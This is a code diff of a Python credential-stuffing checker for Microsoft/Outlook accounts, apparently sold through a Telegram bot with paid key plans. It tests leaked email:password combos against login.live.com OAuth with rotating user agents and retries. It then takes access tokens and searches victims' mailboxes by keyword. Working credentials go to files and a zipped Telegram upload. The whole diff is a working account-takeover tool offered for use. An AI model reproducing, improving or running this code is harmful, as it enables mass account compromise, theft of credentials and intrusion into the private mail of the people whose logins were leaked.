+        p.mkdir(parents=True, exist_ok=True)
+
+
+def save(resp):
+    ensure_dirs()
+    line = f"{resp['email']}:{resp['pw']}\n"
+    info = resp.get("info", {})
+    kw_details = info.get("kw_details", {})
+
+    with open(RESULTS_PATH / "octohit_all.txt", "a", encoding="utf-8") as f:
+        f.write(line)
+
+    if resp["status"] == "valid":
+        if kw_details:
+            with open(RESULTS_PATH / "hits" / "hitxensar.txt", "a", encoding="utf-8") as f:
+                f.write(line)
+        else:
+            with open(RESULTS_PATH / "valid" / "hitxensar.txt", "a", encoding="utf-8") as f:
+                f.write(line)
+
+    elif resp["status"] == "2fa":
+        with open(RESULTS_PATH / "valid" / "2faxensar.txt", "a", encoding="utf-8") as f:
+            f.write(line)
+
+    elif resp["status"] == "bad":
+        with open(RESULTS_PATH / "octohit_bad.txt", "a", encoding="utf-8") as f:
+            f.write(line)
+
+
+def check_account(email, pw, search_q=None):
+    email = email.strip().lower()
+    domain = email.split("@")[-1] if "@" in email else "?"
+
+    keywords = []
+    if search_q:
+        keywords = [kw.strip() for kw in search_q.replace(",", "\n").splitlines() if kw.strip()]
+
+    max_retries = 3
+
+    for attempt in range(max_retries):
+        if STOP_FLAG.is_set():
+            return build_result(email, pw, domain, "error", "stopped")
+        session = requests.Session()
+        try:
+            ua = random_ua()
+
+            auth_resp = session.get(
+                "https://login.live.com/oauth20_authorize.srf"
+                "?client_id=00000000402B5328"
+                "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+                "&scope=service::user.auth.xboxlive.com::MBI_SSL"
+                "&display=touch&response_type=token&locale=en",
+                headers={"User-Agent": ua},
+                timeout=10,
+            )
+            if auth_resp.status_code != 200:
+                if attempt < max_retries - 1:
+                    time.sleep(0.3)
+                    continue
+                return build_result(email, pw, domain, "error", f"connect failed ({auth_resp.status_code})")
+
+            ppft_m = re.search(r'value=\\"(.+?)\\"', auth_resp.text)
+            if not ppft_m:
+                if attempt < max_retries - 1:
+                    time.sleep(0.3)
+                    continue
+                return build_result(email, pw, domain, "error", "no PPFT")
+            ppft = ppft_m.group(1)
+
+            urlpost_m = re.search(r'\\"urlPost\\":\\"([^\\"]+)\\"', auth_resp.text) or re.search(
+                r'"urlPost":"([^"]+)"', auth_resp.text
+            )
+            if not urlpost_m:
+                if attempt < max_retries - 1:
+                    time.sleep(0.3)
+                    continue
+                return build_result(email, pw, domain, "error", "no urlPost")
+            urlpost = urlpost_m.group(1)
+
+            post_resp = session.post(
+                urlpost,
+                data={
+                    "i13": "1",
+                    "login": email,
+                    "loginfmt": email,
+                    "type": "11",
+                    "LoginOptions": "1",
+                    "passwd": pw,
+                    "ps": "2",
+                    "PPFT": ppft,
+                    "PPSX": "PassportR",
+                    "NewUser": "1",
+                    "FoundMSAs": "",
+                    "fspost": "0",
+                    "i21": "0",
+                    "CookieDisclosure": "0",
+                    "IsFidoSupported": "0",
+                    "i19": "9960",
+                },
+                headers={
+                    "User-Agent": ua,
+                    "Origin": "https://login.live.com",
+                    "Content-Type": "application/x-www-form-urlencoded",
+                    "Referer": auth_resp.url,
+                },
+                allow_redirects=False,
+                timeout=10,
+            )
+            loc1 = post_resp.headers.get("Location", "")
+            pplstate = session.cookies.get("PPLState") or ""
+
+            if "access_token=" not in loc1 and pplstate != "1":
+                post_text = (post_resp.text or "").lower()
+                if "incorrect" in post_text or "doesn" in post_text:
+                    return build_result(email, pw, domain, "bad", "invalid credentials")
+                if any(k in post_text for k in ("too many", "rate limit", "temporarily", "try again", "locked")):
+                    if attempt < max_retries - 1:
+                        time.sleep(0.5)
                         continue
-                    if "message" not in update: continue
-                    msg = update["message"]
-                    chat_id = msg["chat"]["id"]
-                    text = msg.get("text", "")
-                    
-                    if "document" in msg:
-                        file_id = msg["document"]["file_id"]
-                        if chat_id in proxy_waiting:
-                            content = download_file(file_id)
-                            if content:
-                                count = load_user_proxies(chat_id, content)
-                                send_message(chat_id, f"✅ {count} proxies loaded!")
-                            else: send_message(chat_id, "❌ Download failed.")
-                            del proxy_waiting[chat_id]
-                            continue
-                        if chat_id in multi_bekleyen:
-                            multi_bekleyen[chat_id].append(file_id)
-                            send_message(chat_id, f"📂 Added. Total: {len(multi_bekleyen[chat_id])}. /bitti")
-                        else:
-                            send_message(chat_id, "📂 Downloading...")
-                            content = download_file(file_id)
-                            if content:
-                                with open("uploaded_combo.txt", "w", encoding="utf-8") as f: f.write(content)
-                                accounts = cokludosyayukle(["uploaded_combo.txt"])
-                                if accounts:
-                                    send_message(chat_id, f"🔱 {len(accounts)} accounts. Scanning...")
-                                    user_id = str(chat_id)
-                                    if user_id in users_db:
-                                        users_db[user_id]["daily_used"] = users_db[user_id].get("daily_used", 0) + len(accounts)
-                                        save_db()
-                                    threading.Thread(target=tarama_yap, args=(chat_id, accounts, "combo"), daemon=True).start()
-                                else: send_message(chat_id, "❌ No accounts found.")
-                    elif text == "/start": ana_menu(chat_id)
-                    elif text == "/stop":
-                        tarama_durdur[chat_id] = True
-                        send_message(chat_id, "⏹️ Stopping...")
-                    elif text == "/durum": durum_menu(chat_id)
-                    elif text == "/key " or text.startswith("/key "):
-                        key = text.split(" ", 1)[1].strip() if " " in text else ""
-                        if key in keys_db:
-                            kd = keys_db[key]
-                            keys_db[key]["bound_to"] = str(chat_id)
-                            if not kd.get("expires"):
-                                dur = PLANS[kd["type"]]["duration"]
-                                if dur: keys_db[key]["expires"] = (datetime.now() + timedelta(hours=dur)).isoformat()
-                            uid = str(chat_id)
-                            if uid not in users_db: users_db[uid] = {}
-                            users_db[uid]["plan"] = kd["type"]
-                            users_db[uid]["key_expires"] = keys_db[key]["expires"]
-                            users_db[uid]["daily_used"] = 0
-                            save_db()
-                            send_message(chat_id, f"✅ KEY ACTIVATED\n📋 Plan: {get_plan_info(kd['type'])['name']}")
-                        else: send_message(chat_id, "❌ Invalid key.")
-                    elif text == "/bitti":
-                        if chat_id in multi_bekleyen and multi_bekleyen[chat_id]:
-                            send_message(chat_id, "📂 Merging...")
-                            tum = []
-                            for fid in multi_bekleyen[chat_id]:
-                                content = download_file(fid)
-                                if content:
-                                    with open(f"multi_{fid}.txt", "w", encoding="utf-8") as f: f.write(content)
-                                    tum.extend(cokludosyayukle([f"multi_{fid}.txt"]))
-                            benzersiz = list(dict.fromkeys(tum))
-                            if benzersiz:
-                                send_message(chat_id, f"🔱 {len(benzersiz)} accounts. Scanning...")
-                                user_id = str(chat_id)
-                                if user_id in users_db:
-                                    users_db[user_id]["daily_used"] = users_db[user_id].get("daily_used", 0) + len(benzersiz)
-                                    save_db()
-                                threading.Thread(target=tarama_yap, args=(chat_id, benzersiz, "multi"), daemon=True).start()
-                            else: send_message(chat_id, "❌ No valid accounts.")
-                            del multi_bekleyen[chat_id]
-                        else: send_message(chat_id, "❌ Start Multi Scan first.")
+                    return build_result(email, pw, domain, "error", "throttled")
+                if "passkey" in post_text or "sign in another way" in post_text:
+                    return build_result(email, pw, domain, "2fa", "passkey/2FA required")
+                if attempt < max_retries - 1:
+                    time.sleep(0.3)
+                    continue
+                return build_result(email, pw, domain, "error", "no token in response")
+
+            cid = (post_resp.cookies.get("MSPCID") or uuid.uuid4().hex[:16]).upper()
+            ms_token = None
+
+            def try_token(url):
+                try:
+                    r = session.get(url, headers={"User-Agent": ua}, allow_redirects=False, timeout=10)
+                    loc = r.headers.get("Location", "")
+                    if "access_token=" in loc:
+                        return unquote(loc.split("access_token=")[1].split("&")[0])
+                except Exception:
+                    pass
+                return None
+
+            ms_token = ms_token or try_token(
+                "https://login.live.com/oauth20_authorize.srf?client_id=0000000048170EF2"
+                "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+                f"&scope={quote('https://substrate.office.com/User-Internal.ReadWrite')}"
+                "&response_type=token&prompt=none"
+            )
+            ms_token = ms_token or try_token(
+                "https://login.live.com/oauth20_authorize.srf?client_id=0000000048170EF2"
+                "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+                "&scope=service::outlook.office.com::MBI_SSL"
+                "&response_type=token&prompt=none"
+            )
+            if not ms_token:
+                try:
+                    r = session.get(
+                        "https://login.live.com/oauth20_authorize.srf?client_id=0000000048170EF2"
+                        "&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+                        f"&scope={quote('https://substrate.office.com/User-Internal.ReadWrite')}"
+                        "&display=touch&response_type=token&locale=en",
+                        headers={"User-Agent": ua},
+                        timeout=10,
+                    )
+                    if "access_token=" in r.url:
+                        ms_token = unquote(r.url.split("access_token=")[1].split("&")[0])
+                except Exception:
+                    pass
+
+            location = "Unknown"
+            if ms_token:
+                try:
+                    pr = session.get(
+                        "https://substrate.office.com/profileb2/v2.0/me/V1Profile",
+                        headers={
+                            "Authorization": f"Bearer {ms_token}",
+                            "X-AnchorMailbox": f"CID:{cid}",
+                            "User-Agent": "Outlook-Android/2.0",
+                        },
+                        timeout=10,
+                    )
+                    if pr.status_code == 200:
+                        location = (pr.json().get("accounts") or [{}])[0].get("location", "Unknown")
+                except Exception:
+                    pass
+
+            inbox_count = 0
+            if ms_token:
+                try:
+                    sr = session.post(
+                        f"https://outlook.live.com/owa/{email}/startupdata.ashx?app=Mini&n=0",
+                        headers={
+                            "authorization": f"Bearer {ms_token}",
+                            "x-owa-sessionid": str(uuid.uuid4()),
+                            "X-AnchorMailbox": f"CID:{cid}",
+                            "User-Agent": "Outlook-Android/2.0",
+                        },
+                        data="",
+                        timeout=10,
+                    )
+                    if sr.status_code == 200:
+                        m = re.search(r'"TotalCount":(\d+)', sr.text)
+                        inbox_count = int(m.group(1)) if m else 0
+                except Exception:
+                    pass
+
+                if inbox_count == 0:
+                    try:
+                        sid = str(uuid.uuid4())
+                        sr = session.post(
+                            "https://substrate.office.com/search/api/v2/query",
+                            headers=substrate_headers(ms_token, cid),
+                            json={
+                                "Cvid": sid,
+                                "Scenario": {"Name": "owa.react"},
+                                "TimeZone": "UTC",
+                                "TextDecorations": "Off",
+                                "EntityRequests": [
+                                    {
+                                        "EntityType": "Conversation",
+                                        "ContentSources": ["Exchange"],
+                                        "Filter": {"Or": [{"Term": {"DistinguishedFolderName": "msgfolderroot"}}]},
+                                        "From": 0,
+                                        "Query": {"QueryString": "*"},
+                                        "Size": 1,
+                                        "Sort": [{"Field": "Time", "SortDirection": "Desc"}],
+                                    }
+                                ],
+                                "LogicalId": sid,
+                            },
+                            timeout=10,
+                        )
+                        if sr.status_code == 200:
+                            inbox_count = sr.json()["EntitySets"][0]["ResultSets"][0].get("Total", 0)
+                    except Exception:
+                        pass
+
+            kw_details = {}
+            if keywords and ms_token:
+                search_headers = {
+                    "Authorization": f"Bearer {ms_token}",
+                    "X-AnchorMailbox": f"CID:{cid}",
+                }
+
+                def search_kw(kw):
+                    query = f"from:{kw}" if "@" in kw else kw
+                    sid = str(uuid.uuid4())
+                    payload = {
+                        "Cvid": sid,
+                        "Scenario": {"Name": "owa.react"},
+                        "TimeZone": "UTC",
+                        "TextDecorations": "Off",
+                        "EntityRequests": [
+                            {
+                                "EntityType": "Conversation",
+                                "ContentSources": ["Exchange"],
+                                "Filter": {
+                                    "Or": [
+                                        {"Term": {"DistinguishedFolderName": "msgfolderroot"}},
+                                        {"Term": {"DistinguishedFolderName": "DeletedItems"}},
+                                    ]
+                                },
+                                "From": 0,
+                                "Query": {"QueryString": query},
+                                "Size": 25,
+                                "Sort": [
+                                    {"Field": "Score", "SortDirection": "Desc", "Count": 3},
+                                    {"Field": "Time", "SortDirection": "Desc"},
+                                ],
+                                "EnableTopResults": True,
+                                "TopResultsCount": 3,
+                            }
+                        ],
+                        "LogicalId": sid,
+                    }
+                    try:
+                        r = session.post(
+                            "https://substrate.office.com/search/api/v2/query",
+                            headers={
+                                **search_headers,
+                                "Accept": "application/json",
+                                "User-Agent": "Outlook-Android/2.0",
+                                "X-Routing-Hint": f"CID:{cid}",
+                            },
+                            json=payload,
+                            timeout=10,
+                        )
+                        if r.status_code != 200:
+                            return
+                        total_count = 0
+                        try:
+                            total_count = r.json()["EntitySets"][0]["ResultSets"][0].get("Total", 0)
+                        except Exception:
+                            pass
+                        if total_count <= 0:
+                            return
+                        subject = "N/A"
+                        for pat in ('"Subject":"', '"Topic":"', '"Preview":"'):
+                            m = re.search(pat + r'([^"]+)', r.text)
+                            if m and m.group(1):
+                                subject = m.group(1)[:100]
+                                break
+                        date_str = "N/A"
+                        for pat in (
+                            '"DateTimeReceived":"',
+                            '"ReceivedDateTime":"',
+                            '"DateTimeSent":"',
+                            '"SentDateTime":"',
+                            '"DateTimeCreated":"',
+                            '"LastModifiedTime":"',
+                            '"Time":"',
+                            '"SortTime":"',
+                        ):
+                            m = re.search(pat + r'([^"]+)', r.text)
+                            if m and m.group(1):
+                                dm = re.search(r"(\d{4}-\d{2}-\d{2})", m.group(1))
+                                date_str = dm.group(1) if dm else m.group(1)[:10]
+                                break
+                        with LOCK:
+                            kw_details[kw] = [{"subject": subject, "date": date_str, "count": total_count}]
+                    except Exception:
+                        pass
+
+                with ThreadPoolExecutor(max_workers=min(len(keywords), 6)) as pool:
+                    list(pool.map(search_kw, keywords))
+
+            if not ms_token and inbox_count == 0 and not kw_details:
+                return build_result(email, pw, domain, "error", "flagged (no mail access)")
+
+            return build_result(
+                email,
+                pw,
+                domain,
+                "valid",
+                "ok",
+                info={
+                    "inbox": inbox_count,
+                    "total": inbox_count,
+                    "kw_match": 1 if kw_details else 0,
+                    "kw_details": kw_details,
+                    "location": location,
+                },
+            )
+
+        except requests.Timeout:
+            if attempt < max_retries - 1:
+                time.sleep(0.3)
+                continue
+            return build_result(email, pw, domain, "error", "timeout")
+        except requests.ConnectionError as e:
+            if attempt < max_retries - 1:
+                time.sleep(0.3)
+                continue
+            return build_result(email, pw, domain, "error", f"connection: {str(e)[:40]}")
         except Exception as e:
-            print(f"[LOOP] {e}", flush=True)
-            time.sleep(5)
+            if attempt < max_retries - 1:
+                time.sleep(0.3)
+                continue
+            return build_result(email, pw, domain, "error", str(e)[:60])
+
+    return build_result(email, pw, domain, "error", "oauth failed after retries")
+
+
+def worker(email, pw, search_q, bar_width=28):
+    if STOP_FLAG.is_set():
+        return None
+    res = check_account(email, pw, search_q)
+    if res is None:
+        return None
+
+    save(res)
+
+    with LOCK:
+        COUNTERS["done"] += 1
+        st = res["status"]
+        if st == "valid":
+            COUNTERS["valid"] += 1
+            VALID_LIST.append(f"{res['email']}:{res['pw']}")
+            if res["info"].get("kw_match"):
+                COUNTERS["hit"] += 1
+                HIT_LIST.append(f"{res['email']}:{res['pw']}")
+        elif st == "2fa":
+            COUNTERS["2fa"] += 1
+            TWOFA_LIST.append(f"{res['email']}:{res['pw']}")
+        elif st == "bad":
+            COUNTERS["bad"] += 1
+        else:
+            COUNTERS["error"] += 1
+
+        done = COUNTERS["done"]
+        total = COUNTERS["total"] or 1
+        pct = int(100 * done / total)
+        filled = int(bar_width * done / total)
+        bar = "█" * filled + "░" * (bar_width - filled)
+        elapsed = int(time.time() - T_START)
+        mm, ss = divmod(elapsed, 60)
+
+        line = (
+            f"\r{C.GRY}[{bar}]{C.R} {C.B}{pct:3d}%{C.R} "
+            f"{C.GRN}✓{COUNTERS['valid']}{C.R} "
+            f"{C.RED}✗{COUNTERS['bad']}{C.R} "
+            f"{C.CYN}🔒{COUNTERS['2fa']}{C.R} "
+            f"{C.MAG}◆{COUNTERS['hit']}{C.R} "
+            f"{C.YEL}!{COUNTERS['error']}{C.R} "
+            f"{C.DIM}{mm:02d}:{ss:02d}{C.R}"
+        )
+        sys.stdout.write(line)
+        sys.stdout.flush()
+    return res
+
+
+def load_combos(path):
+    combos = []
+    p = Path(path)
+    if not p.exists():
+        return combos
+    with open(p, "r", encoding="utf-8", errors="ignore") as f:
+        for raw in f:
+            raw = raw.strip()
+            if not raw or ":" not in raw:
+                continue
+            email, pw = raw.split(":", 1)
+            if "@" in email and pw:
+                combos.append((email.strip(), pw.strip()))
+    return combos
+
+
+def dedup_combos(combo_lists):
+    seen = set()
+    result = []
+    for lst in combo_lists:
+        for email, pw in lst:
+            key = f"{email.lower()}:{pw}"
+            if key in seen:
+                continue
+            seen.add(key)
+            result.append((email, pw))
+    return result
+
+
+def make_zip():
+    ensure_dirs()
+    ts = time.strftime("%Y%m%d_%H%M%S")
+    zip_name = f"xensar_{ts}.zip"
+    zip_file = ZIP_PATH / zip_name
+    tmp_dir = ZIP_PATH / f"tmp_{ts}"
+    tmp_dir.mkdir(parents=True, exist_ok=True)
+
+    if HIT_LIST:
+        (tmp_dir / "hitxensar.txt").write_text("\n".join(HIT_LIST) + "\n", encoding="utf-8")
+    if TWOFA_LIST:
+        (tmp_dir / "2faxensar.txt").write_text("\n".join(TWOFA_LIST) + "\n", encoding="utf-8")
+    if VALID_LIST:
+        (tmp_dir / "allxensar.txt").write_text("\n".join(VALID_LIST) + "\n", encoding="utf-8")
+
+    if not any((HIT_LIST, TWOFA_LIST, VALID_LIST)):
+        shutil.rmtree(tmp_dir, ignore_errors=True)
+        return None
+
+    with zipfile.ZipFile(zip_file, "w", zipfile.ZIP_DEFLATED) as zf:
+        for f in tmp_dir.iterdir():
+            zf.write(f, arcname=f.name)
+
+    shutil.rmtree(tmp_dir, ignore_errors=True)
+    return zip_file
+
+
+def show_menu(combo_paths, threads, keywords):
+    print(f"{C.DIM}────────────────────────────────────────{C.R}")
+    combo_disp = ", ".join(combo_paths) if combo_paths else ""
+    kw_disp = keywords if keywords else ""
+    print(f"  {C.GRN}[1]{C.R} Combo dosyası(ları)  {C.DIM}{combo_disp}{C.R}")
+    print(f"  {C.GRN}[2]{C.R} Thread               {C.DIM}{threads}{C.R}")
+    print(f"  {C.GRN}[3]{C.R} Keyword              {C.DIM}{kw_disp}{C.R}")
+    print(f"  {C.MAG}[4]{C.R} Başlat")
+    print(f"  {C.GRY}[0]{C.R} Çık")
+    print(f"{C.DIM}────────────────────────────────────────{C.R}")
+
+
+def main():
+    global T_START, TG_STATUS_MSG_ID
+    combo_paths = []
+    threads = 8
+    keywords = ""
+
+    banner()
+
+    if tg_enabled():
+        ok, info = tg_test()
+        if ok:
+            print(f"{C.GRN}✓ telegram: @{info}{C.R}")
+            start_bot()
+        else:
+            print(f"{C.RED}✗ telegram: {info}{C.R}")
+
+    while True:
+        show_menu(combo_paths, threads, keywords)
+        choice = input(f"{C.CYN}seçim ▸ {C.R}").strip()
+
+        if choice == "0":
+            print(f"{C.GRY}çıkılıyor...{C.R}")
+            sys.exit(0)
+
+        elif choice == "1":
+            raw = input(f"{C.CYN}combo yolu (virgülle birden fazla) ▸ {C.R}").strip().strip('"').strip("'")
+            if not raw:
+                continue
+            parts = [p.strip().strip('"').strip("'") for p in raw.split(",") if p.strip()]
+            valid = []
+            for p in parts:
+                if Path(p).exists():
+                    valid.append(p)
+                else:
+                    print(f"{C.RED}dosya yok: {p}{C.R}")
+            if valid:
+                combo_paths = valid
+                print(f"{C.GRN}✓ {len(combo_paths)} dosya{C.R}")
+
+        elif choice == "2":
+            raw = input(f"{C.CYN}thread (1-30, boş=8) ▸ {C.R}").strip()
+            if raw == "":
+                threads = 8
+            else:
+                try:
+                    threads = max(1, min(30, int(raw)))
+                except ValueError:
+                    threads = 8
+            print(f"{C.GRN}✓ thread: {threads}{C.R}")
+
+        elif choice == "3":
+            keywords = input(f"{C.CYN}keyword (virgülle, boş=yok) ▸ {C.R}").strip()
+            if keywords:
+                print(f"{C.GRN}✓ {keywords}{C.R}")
+
+        elif choice == "4":
+            if not combo_paths:
+                print(f"{C.RED}önce combo dosyası seç (1){C.R}")
+                continue
+
+            all_lists = [load_combos(p) for p in combo_paths]
+            total_raw = sum(len(l) for l in all_lists)
+            combos = dedup_combos(all_lists)
+            dup_count = total_raw - len(combos)
+
+            if not combos:
+                print(f"{C.RED}geçerli combo yok{C.R}")
+                continue
+
+            COUNTERS.update({"valid": 0, "bad": 0, "error": 0, "hit": 0, "2fa": 0, "done": 0, "total": len(combos)})
+            HIT_LIST.clear()
+            TWOFA_LIST.clear()
+            VALID_LIST.clear()
+            STOP_FLAG.clear()
+            RUNNING.set()
+            T_START = time.time()
+
+            print()
+            log(f"{C.B}başlıyor{C.R} — {len(combos)} combo · {threads} thread · xensar", C.CYN)
+            if dup_count > 0:
+                log(f"dedup: {dup_count} tekrar silindi", C.DIM)
+            log(f"çıktı: {RESULTS_PATH}", C.DIM)
+            if keywords:
+                log(f"kelimeler: {keywords}", C.DIM)
+            print()
+
+            if tg_enabled():
+                r = tg_send(status_text())
+                if r and r.get("ok"):
+                    TG_STATUS_MSG_ID = r["result"]["message_id"]
+                    threading.Thread(target=status_update_loop, daemon=True).start()
+                else:
+                    TG_STATUS_MSG_ID = None
+
+            with ThreadPoolExecutor(max_workers=threads) as pool:
+                futs = [pool.submit(worker, e, p, keywords) for e, p in combos]
+                for _ in as_completed(futs):
+                    pass
+
+            RUNNING.clear()
+
+            print("\n")
+            elapsed = int(time.time() - T_START)
+            mm, ss = divmod(elapsed, 60)
+            reason = "Durduruldu" if STOP_FLAG.is_set() else "Bitti"
+            log(
+                f"{C.B}{reason}{C.R} — {C.GRN}valid:{COUNTERS['valid']}{C.R} "
+                f"{C.RED}bad:{COUNTERS['bad']}{C.R} "
+                f"{C.CYN}2fa:{COUNTERS['2fa']}{C.R} "
+                f"{C.MAG}hit:{COUNTERS['hit']}{C.R} "
+                f"{C.YEL}error:{COUNTERS['error']}{C.R} "
+                f"{C.DIM}({mm:02d}:{ss:02d}){C.R}",
+                C.CYN,
+            )
+            log(f"sonuçlar: {RESULTS_PATH}", C.DIM)
+
+            if tg_enabled():
+                if TG_STATUS_MSG_ID:
+                    tg_edit(TG_STATUS_MSG_ID, status_text_done(reason))
+                else:
+                    tg_send(status_text_done(reason))
+
+                zf = make_zip()
+                if zf:
+                    tg_send_doc(
+                        zf,
+                        caption=f"📦 <b>{reason}</b>\nvalid:{COUNTERS['valid']} · 2fa:{COUNTERS['2fa']} · hit:{COUNTERS['hit']}\nxensar",
+                    )
+                    log(f"zip gönderildi: {zf.name}", C.GRN)
+                else:
+                    tg_send("📦 Sonuç yok — zip oluşturulmadı")
+
+            print()
+            input(f"{C.DIM}Enter — menüye dön{C.R}")
+
+        else:
+            print(f"{C.RED}geçersiz seçim{C.R}")
+
 
 if __name__ == "__main__":
-    telegram_bot()
+    main()
